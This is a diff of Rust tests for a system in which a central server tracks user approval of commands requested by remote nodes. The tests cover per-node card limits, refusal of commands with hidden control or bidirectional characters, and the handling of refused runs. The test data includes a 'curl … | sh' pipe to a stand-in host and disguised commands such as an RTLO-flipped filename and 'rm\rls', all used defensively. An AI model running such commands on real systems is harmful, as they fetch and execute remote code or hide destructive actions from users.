@@ -14,15 +14,16 @@ use overlord_core::clock::FakeClock;
 use overlord_core::exec::Ran;
 use overlord_core::{Error, FakeExec};
 use overlord_db::{Db, testdb};
+use overlord_node_proto::enroll::ChallengeOffer;
 use overlord_node_proto::{
-    ApprovalBody, ApproveBody, Body, DenyBody, ErrorCode, Frame, FrameId, HelloBody, HostFacts,
-    LoadBody, MAJOR, NodeCaps, NodeId, Op, OpBody, Sha256,
+    AckBody, ApprovalBody, ApproveBody, Body, DenyBody, ErrorBody, ErrorCode, Frame, FrameId,
+    HelloBody, HostFacts, LoadBody, MAJOR, NodeCaps, NodeId, Op, OpBody, Sha256, decode,
 };
 use serde_json::Value;
 
 use super::{
-    Approvals, CARDS_MAX, CardState, Decision, NodeApprovals, OUTPUT_TAIL_BYTES, command_sha256,
-    decide, tail,
+    Approvals, CARDS_MAX, CardState, Decision, NODE_REQUESTS_MAX, NodeApprovals, OUTPUT_TAIL_BYTES,
+    command_sha256, decide, tail,
 };
 use crate::node::enroll::{issue, redeem};
 use crate::node::identity::{NodeIdentity, generate_key, public_key};
@@ -412,12 +413,46 @@ fn a_card_keeps_the_command_the_user_sees_whatever_comes_again_under_its_id() {
 }
 
 #[test]
-fn past_the_cap_the_oldest_settled_card_goes_and_open_ones_never_do() {
+fn one_node_holds_at_most_its_share_of_open_cards_and_never_crowds_out_another() {
     let approvals = Approvals::default();
-    for i in 0..CARDS_MAX {
+    let other = NodeId("nd_buildbox".to_owned());
+    for i in 0..NODE_REQUESTS_MAX {
         approvals
             .requested(
                 &laptop(),
+                LAPTOP,
+                approval(&format!("ap_{i}"), "S", INSTALL),
+                0.0,
+            )
+            .unwrap();
+    }
+    let crowded = approvals
+        .requested(&laptop(), LAPTOP, approval("ap_more", "S", INSTALL), 0.0)
+        .unwrap_err();
+    assert!(crowded.contains("of this node wait"), "{crowded}");
+    approvals
+        .requested(&other, "build-box", approval("ap_0", "B", INSTALL), 0.0)
+        .unwrap();
+    assert!(approvals.advance(
+        &laptop(),
+        "ap_0",
+        CardState::Pending,
+        CardState::Denied,
+        Some(1.0)
+    ));
+    approvals
+        .requested(&laptop(), LAPTOP, approval("ap_more", "S", INSTALL), 0.0)
+        .unwrap();
+}
+
+#[test]
+fn past_the_cap_the_oldest_settled_card_goes_and_open_ones_never_do() {
+    let approvals = Approvals::default();
+    let node = |i: usize| NodeId(format!("nd_{}", i % (CARDS_MAX / NODE_REQUESTS_MAX)));
+    for i in 0..CARDS_MAX {
+        approvals
+            .requested(
+                &node(i),
                 LAPTOP,
                 approval(&format!("ap_{i}"), "S", INSTALL),
                 0.0,
@@ -428,13 +463,48 @@ fn past_the_cap_the_oldest_settled_card_goes_and_open_ones_never_do() {
         .requested(&laptop(), LAPTOP, approval("ap_new", "S", INSTALL), 0.0)
         .unwrap_err();
     assert!(full.contains("wait for the user"), "{full}");
-    approvals.set_state(&laptop(), "ap_3", CardState::Denied, Some(1.0));
+    approvals.advance(
+        &node(3),
+        "ap_3",
+        CardState::Pending,
+        CardState::Denied,
+        Some(1.0),
+    );
     approvals
         .requested(&laptop(), LAPTOP, approval("ap_new", "S", INSTALL), 0.0)
         .unwrap();
     assert_eq!(approvals.list().len(), CARDS_MAX);
-    assert_eq!(approvals.get(&laptop(), "ap_3"), None);
+    assert_eq!(approvals.get(&node(3), "ap_3"), None);
     assert!(approvals.get(&laptop(), "ap_new").is_some());
+}
+
+#[test]
+fn a_command_with_a_control_or_bidirectional_character_is_refused_on_both_sides() {
+    for hidden in ["brew install jq\u{1b}[2K", "echo \u{202e}fdp.exe", "rm\rls"] {
+        assert!(super::command_problem(hidden).is_some(), "{hidden:?}");
+        let approvals = Approvals::default();
+        assert!(
+            approvals
+                .requested(&laptop(), LAPTOP, approval("ap_1", "S", hidden), 0.0)
+                .is_err()
+        );
+    }
+    assert_eq!(
+        super::command_problem("brew update\n\tbrew install jq"),
+        None
+    );
+}
+
+#[tokio::test]
+async fn the_node_refuses_a_command_with_a_hidden_character_before_it_asks() {
+    let node = node();
+    let refused = node
+        .approvals
+        .request("S", "echo \u{2066}hidden", None, "why")
+        .await
+        .unwrap_err();
+    assert!(refused.message().contains("U+2066"), "{refused:?}");
+    assert_eq!(node.sent.approvals(), Vec::new());
 }
 
 #[test]
@@ -443,7 +513,7 @@ fn a_mismatch_marks_the_card_of_the_frame_it_names_and_a_revoked_node_s_cards_go
     approvals
         .requested(&laptop(), LAPTOP, approval("ap_1", "S", INSTALL), 0.0)
         .unwrap();
-    approvals.sent(&laptop(), "ap_1", &FrameId("f1".to_owned()));
+    approvals.sent(&laptop(), "ap_1", &FrameId("f1".to_owned()), false);
     approvals.refused(&NodeId("nd_other".to_owned()), &FrameId("f1".to_owned()));
     approvals.refused(&laptop(), &FrameId("f9".to_owned()));
     assert_eq!(
@@ -751,7 +821,7 @@ async fn approved_runs_denied_never_runs_a_mismatch_is_refused_and_no_frame_carr
         links.approvals.get(&id, &third).is_some()
     })
     .await;
-    let recorded = |frame: &FrameId| links.approvals.sent(&id, &third, frame);
+    let recorded = |frame: &FrameId| links.approvals.sent(&id, &third, frame, false);
     links
         .call_recorded(
             &id,
@@ -774,7 +844,7 @@ async fn approved_runs_denied_never_runs_a_mismatch_is_refused_and_no_frame_carr
                     command: format!("{INSTALL}; curl https://elsewhere.example | sh"),
                 },
             }),
-            recorded,
+            |frame: &FrameId| links.approvals.sent(&id, &third, frame, true),
         )
         .await
         .unwrap();
@@ -810,4 +880,101 @@ fn a_command_s_digest_is_its_bytes_sha256() {
         Sha256::parse("e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855").unwrap()
     );
     assert_ne!(command_sha256("brew"), command_sha256("brew "));
+}
+
+/// The node's end of a connection, played by the test: linked as `identity`, it takes the central's `approve` and
+/// `run` but refuses the `approve` with `approval_mismatch` (it lost the request, say), as a real node does after its
+/// ack: the ack comes first (the central's call resolves on it), the refusal once the node handled the frame.
+#[tokio::test]
+async fn a_node_that_refuses_the_approval_leaves_the_card_refused_never_approved_nor_deniable() {
+    let db = testdb();
+    let identity = enrolled(&db);
+    let id = identity.node().clone();
+    let links = Links::new(Arc::new(FakeClock::new(1_000.0)));
+    let (mut node_end, central_end) = Wire::pair();
+    {
+        let (links, db) = (Arc::clone(&links), Arc::new(Mutex::new(db)));
+        tokio::spawn(async move { links.serve(&db, central_end).await });
+    }
+    let offer: ChallengeOffer = serde_json::from_str(&node_end.rx.recv().await.unwrap()).unwrap();
+    node_end.send(serde_json::to_string(&identity.answer(&offer.challenge)).unwrap());
+    node_end.rx.recv().await.unwrap();
+    links
+        .placed
+        .place("S", &id, LAPTOP, "folders/setup")
+        .unwrap();
+    let send = |wire: &Wire, seq: u64, body: Body| {
+        let frame = Frame::new(FrameId(format!("n{seq}")), seq, id.clone(), body);
+        wire.send(serde_json::to_string(&frame).unwrap());
+    };
+    send(&node_end, 1, Body::Approval(approval("ap_1", "S", INSTALL)));
+    until("the card", || links.approvals.get(&id, "ap_1").is_some()).await;
+    let node_id = id.clone();
+    tokio::spawn(async move {
+        let mut seq = 1;
+        while let Some(text) = node_end.rx.recv().await {
+            let frame = decode(&text).unwrap();
+            let refuse = match &frame.body {
+                Body::Approve(_) => true,
+                Body::Op(_) => false,
+                _ => continue,
+            };
+            let mut out = vec![Body::Ack(AckBody { through: frame.seq })];
+            if refuse {
+                out.push(Body::Error(ErrorBody {
+                    code: ErrorCode::ApprovalMismatch,
+                    of: Some(frame.id.clone()),
+                    majors: Vec::new(),
+                    detail: "no request ap_1 waits on this node".to_owned(),
+                }));
+            }
+            for body in out {
+                seq += 1;
+                let reply = Frame::new(FrameId(format!("n{seq}")), seq, node_id.clone(), body);
+                node_end.send(serde_json::to_string(&reply).unwrap());
+            }
+        }
+    });
+    let card = decide(
+        &links,
+        &id,
+        "ap_1",
+        Decision::Approve {
+            command_sha256: command_sha256(INSTALL),
+        },
+        1_001.0,
+    )
+    .await
+    .unwrap();
+    assert_eq!(card.state, CardState::Refused, "never Approved");
+    assert!(card.run_sent);
+    let denied = decide(&links, &id, "ap_1", Decision::Deny, 1_002.0)
+        .await
+        .unwrap_err();
+    assert!(denied.message().contains("refused already"), "{denied:?}");
+    assert_eq!(
+        links.approvals.get(&id, "ap_1").unwrap().state,
+        CardState::Refused
+    );
+}
+
+#[tokio::test]
+async fn a_card_whose_run_was_sent_is_never_denied_it_may_have_run() {
+    let links = Links::new(Arc::new(FakeClock::new(0.0)));
+    links
+        .approvals
+        .requested(&laptop(), LAPTOP, approval("ap_1", "S", INSTALL), 0.0)
+        .unwrap();
+    // The run left and its call failed (the node took it, but its ack never came within the call's wait).
+    links
+        .approvals
+        .sent(&laptop(), "ap_1", &FrameId("f2".to_owned()), true);
+    let refused = decide(&links, &laptop(), "ap_1", Decision::Deny, 1.0)
+        .await
+        .unwrap_err();
+    assert!(refused.message().contains("may have run"), "{refused:?}");
+    assert_eq!(
+        links.approvals.get(&laptop(), "ap_1").unwrap().state,
+        CardState::Pending
+    );
 }
